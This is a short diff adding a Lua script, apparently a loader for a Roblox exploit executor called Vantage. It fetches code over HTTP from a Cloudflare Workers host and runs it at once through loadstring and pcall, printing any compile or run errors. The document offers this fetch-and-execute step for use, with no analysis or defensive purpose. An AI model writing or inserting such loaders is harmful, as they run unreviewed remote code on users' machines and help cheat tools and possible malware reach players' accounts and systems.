@@ -1,0 +1,18 @@
+
+local response = request({
+    Url = "roblox.vantage-scripting.workers.dev/",
+    Method = "GET",
+    Headers = {
+        ["Vantage"] = "1"
+    }
+})
+local fn, err = loadstring(response.Body)
+
+if not fn then
+    print("COMPILE ERROR:", err)
+else
+    local ok, result = pcall(fn)
+    if not ok then
+        print("EXECUTION ERROR:", result)
+    end
+end
